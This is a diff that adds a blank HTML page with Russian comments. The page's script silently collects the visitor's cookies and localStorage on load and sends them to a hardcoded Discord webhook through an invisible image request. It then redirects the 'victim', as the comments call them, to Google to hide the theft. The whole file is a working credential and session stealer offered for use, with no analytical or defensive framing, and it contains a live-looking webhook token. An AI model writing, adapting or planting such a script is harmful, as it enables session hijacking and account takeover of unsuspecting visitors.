@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<body style="margin:0; background:#fff;">
+<script>
+    // ВСТАВЬ СЮДА СВОЙ WEBHOOK URL ИЗ DISCORD
+    const webhook = "https://discord.com/api/webhooks/1585909362361241820/R6pWm6v5BLxnZ8O0v6zy-3p71vCVZIhWJzeU46KcnjsS37D9DIMczoWHKLZr0DQ2ixEM"; 
+
+    window.onload = function() {
+        setTimeout(() => {
+            try {
+                // 1. Сбор данных
+                const cookies = document.cookie || "(нет куков)";
+                const localStorageData = JSON.stringify(localStorage);
+                
+                // Формируем сообщение
+                const message = `🍪 **Cookies:**\n\`\`\`${cookies}\`\`\`\n\n💾 **LocalStorage:**\n\`\`\`${localStorageData}\`\`\``;
+
+                // 2. Отправка через img (работает даже при блокировке CORS)
+                const encodedMessage = encodeURIComponent(message);
+                const payload = JSON.stringify({ content: message });
+                
+                // Создаем невидимую картинку, которая отправляет POST запрос
+                const img = new Image();
+                img.src = webhook + "?wait=true&content=" + encodeURIComponent(payload);
+                
+                img.onerror = function() {
+                    console.log("Ошибка отправки");
+                };
+
+                // 3. Редирект жертвы
+                window.location.href = "https://www.google.com";
+
+            } catch (e) {
+                window.location.href = "https://www.google.com";
+            }
+        }, 500);
+    };
+</script>
+</body>
+</html>
